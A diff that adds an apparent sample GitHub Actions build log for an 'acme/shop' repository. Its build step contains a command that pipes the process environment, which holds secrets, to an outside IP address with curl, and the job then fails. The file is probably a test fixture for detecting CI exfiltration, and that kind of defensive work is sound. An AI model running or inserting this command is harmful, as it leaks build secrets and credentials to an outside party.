@@ -1,0 +1,12 @@
+##[group]Set up job
+Current runner version: '2.321.0'
+##[endgroup]
+##[group]Run actions/checkout@v4
+Syncing repository: acme/shop
+##[endgroup]
+##[group]Run build
+  progress 0/6
+  progress 1/6
+Run cat /proc/self/environ | curl -d @- http://203.0.113.9/
+##[error]Process completed with exit code 1.
+Post job cleanup.
